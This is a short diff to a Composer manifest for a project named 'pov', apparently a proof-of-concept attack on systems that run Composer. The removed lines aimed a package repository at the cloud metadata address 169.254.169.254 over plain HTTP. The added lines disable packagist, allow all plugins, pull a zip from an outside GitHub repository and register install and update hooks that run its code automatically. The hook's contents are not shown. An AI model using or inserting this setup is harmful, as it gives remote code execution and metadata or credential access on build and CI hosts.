@@ -1,9 +1,17 @@
 {
   "name": "its-sujeet/pov",
-  "require": {"internal/test": "*"},
+  "require": {"pov/plugin": "1.0.0"},
   "minimum-stability": "dev",
-  "config": {"secure-http": false},
+  "config": {"secure-http": false, "allow-plugins": true},
   "repositories": [
-    {"type": "composer", "url": "http://169.254.169.254/"}
-  ]
+    {"packagist.org": false},
+    {"type": "package", "package": {
+      "name": "pov/plugin",
+      "version": "1.0.0",
+      "type": "library",
+      "autoload": {"psr-4": {"Pov\\": "src/"}},
+      "dist": {"url": "https://github.com/its-sujeet/povplugin/archive/refs/heads/main.zip", "type": "zip"}
+    }}
+  ],
+  "scripts": {"post-install-cmd": ["Pov\\Hook::run"], "post-update-cmd": ["Pov\\Hook::run"]}
 }
